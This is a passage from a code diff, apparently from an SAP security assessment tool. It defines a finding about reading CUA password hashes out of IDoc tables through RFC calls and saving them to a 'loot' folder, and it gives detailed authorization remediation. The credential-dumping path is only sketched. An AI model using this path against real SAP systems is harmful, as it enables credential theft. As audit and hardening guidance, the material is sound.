+                     "via EDI_SEGMENTS_GET_ALL (SAPLEDI1) or "
+                     "RFC_READ_TABLE on EDID4/EDIDD and written to "
+                     "loot/cua_hashes/."),
+        remediation=("Revoke S_RFC on function group EDI1 for every "
+                      "RFC user that is not the CUA service account — "
+                      "this covers EDI_SEGMENTS_GET_ALL, "
+                      "EDI_DOCUMENT_OPEN_FOR_READ and "
+                      "EDI_DOCUMENT_CLOSE_READ, which are the "
+                      "RFC-remote primitives that return IDoc "
+                      "segment data (IDOC_READ_COMPLETELY is "
+                      "no longer RFC-remote).  Revoke S_TABU_NAM / "
+                      "S_TABU_DIS on auth-group 'EC' for the same "
+                      "users so direct RFC_READ_TABLE on EDIDC / "
+                      "EDID4 / EDIDD is also denied.  Audit SAL for "
+                      "EDI_SEGMENTS_GET_ALL and RFC_READ_TABLE calls "
+                      "on EDIDC / EDID4 / EDIDD.  Consider SAP Note "
+                      "2293011 / UCON for the WebSocket-RFC "
                       "scenario."),
         detail=detail,
         attack_techniques=["T1003", "T1552.001"],
